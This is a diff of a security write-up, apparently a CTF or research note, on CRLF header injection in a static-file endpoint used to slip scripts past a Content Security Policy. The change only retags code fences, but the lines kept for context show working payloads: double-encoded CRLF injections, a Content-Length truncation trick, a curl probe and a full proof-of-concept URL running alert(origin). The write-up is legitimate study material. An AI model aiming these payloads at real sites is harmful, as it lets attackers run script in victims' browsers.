@@ -40,7 +40,7 @@ script CSP permits.
 4. **Construct outer injection.** Double CRLF → body w/ `<script src="...">`.
    `src` → same vulnerable endpoint w/ double-encoded CRLF.
 
-   ```
+   ```text
    # Outer payload:
    text/html\r\n\r\n<script src="/static/file?type=text/javascript%250d%250a%250d%250aalert(origin)"></script>
 
@@ -56,7 +56,7 @@ script CSP permits.
 
 ### Conceptual Flow
 
-```
+```text
 Victim loads:
   /static/file?type=text/html\r\n\r\n<script src="/static/file?type=text/javascript%0d%0a%0d%0aalert(origin)"></script>
 
@@ -74,7 +74,7 @@ Second request returns:
 
 ### 1. Content-Length Injection
 
-```
+```text
 /static/file?type=text/javascript%0d%0aContent-Length:%2013%0d%0a%0d%0aalert(origin)
 ```
 
@@ -84,7 +84,7 @@ Response — browser reads only 13 bytes, discards trailing.
 
 Per RFC 9112 §6.1, `Transfer-Encoding` overrides `Content-Length`:
 
-```
+```http
 HTTP/1.1 200 OK
 Content-Length: 180
 Content-Type: text/javascript
@@ -142,7 +142,7 @@ curl -v "https://target.example.com/static/file?type=text/html%0d%0a%0d%0aBODY_T
 
 **POC:**
 
-```
+```text
 https://target.example.com/static/file?type=text%2Fhtml%0d%0a%0d%0a%3Cscript+src%3D%22%2Fstatic%2Ffile%3Ftype%3Dtext%2Fjavascript%250d%250aContent-Length%3A%2013%250d%250a%250d%250aalert(origin)%22%3E%3C%2Fscript%3E
 ```
 
